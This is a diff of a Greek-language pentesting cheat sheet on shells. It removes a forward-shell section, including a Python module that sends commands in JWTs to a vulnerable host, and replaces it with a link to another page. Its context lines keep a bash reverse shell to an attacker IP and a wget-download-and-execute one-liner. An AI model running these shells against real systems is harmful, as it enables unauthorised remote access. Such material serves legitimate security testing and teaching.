@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>Κέλυφος προώθησης
-
-Όταν είναι διαθέσιμο το RCE, αλλά ένα αντίστροφο κέλυφος αποκλείεται από τείχος προστασίας, NAT ή φιλτράρισμα εξερχόμενης κίνησης, ένα κέλυφος προώθησης μέσω του καναλιού RCE μπορεί να προσφέρει μια ημι-διαδραστική συνεδρία.<sup>[[12]](#references)</sup>
-
-Ένα προτεινόμενο εργαλείο για αυτόν τον σκοπό είναι το [toboggan](https://github.com/n3rada/toboggan.git), το οποίο περιβάλλει έναν μηχανισμό εκτέλεσης εντολών με μια διαδραστική συνεδρία.<sup>[[12]](#references)</sup>
-
-Για να χρησιμοποιήσετε το toboggan, δημιουργήστε μια λειτουργική μονάδα Python προσαρμοσμένη στο πλαίσιο RCE του συστήματος-στόχου σας· η διεπαφή της μονάδας απαιτεί μια συνάρτηση `execute(command, timeout)` που επιστρέφει την έξοδο της εντολής.<sup>[[12]](#references)</sup> Για παράδειγμα, μια μονάδα με όνομα `nix.py` θα μπορούσε να έχει την εξής δομή:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Εκτελέστε τη μονάδα με την τρέχουσα μορφή γραμμής εντολών του toboggan:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Έτσι ξεκινά η διαδραστική συνεδρία. Για το ενσωματωμένο backend του Burp Suite, χρησιμοποιήστε το `toboggan --request burp_request.xml`· για backend που περιβάλλει εντολές, χρησιμοποιήστε το `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
-
-Μια άλλη δυνατότητα είναι η υλοποίηση κελύφους προώθησης του `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Πρέπει να τροποποιήσετε τα εξής:<sup>[[13]](#references)</sup>
-
-- Το URL του ευάλωτου κεντρικού υπολογιστή
-- Το πρόθεμα και το επίθημα του payload σας (αν υπάρχουν)
-- Ο τρόπος αποστολής του payload (κεφαλίδες; δεδομένα; πρόσθετες πληροφορίες;)
-
-Στη συνέχεια, μπορείτε να **στείλετε εντολές** ή να χρησιμοποιήσετε την **`upgrade` εντολή** για να αποκτήσετε ένα πλήρες PTY· η υλοποίηση ελέγχει την έξοδο σε κατά προσέγγιση διαστήματα 1,3 δευτερολέπτων.<sup>[[13]](#references)</sup>
+Όταν ένα υπάρχον κανάλι RCE λειτουργεί, αλλά ένα κέλυφος σύνδεσης προς τα πίσω μπλοκάρεται από τείχος προστασίας, NAT ή φιλτράρισμα εξερχόμενης κίνησης, χρησιμοποιήστε αντ’ αυτού [κελύφη προώθησης μέσω του καναλιού RCE](../forward-shells-over-rce.md).
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Εγχειρίδιο αναφοράς του Bash: Ανακατευθύνσεις](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Εγχειρίδιο αναφοράς του Bash: Εκκίνηση του Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Οδηγίες ανάπτυξης του Global Socket](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
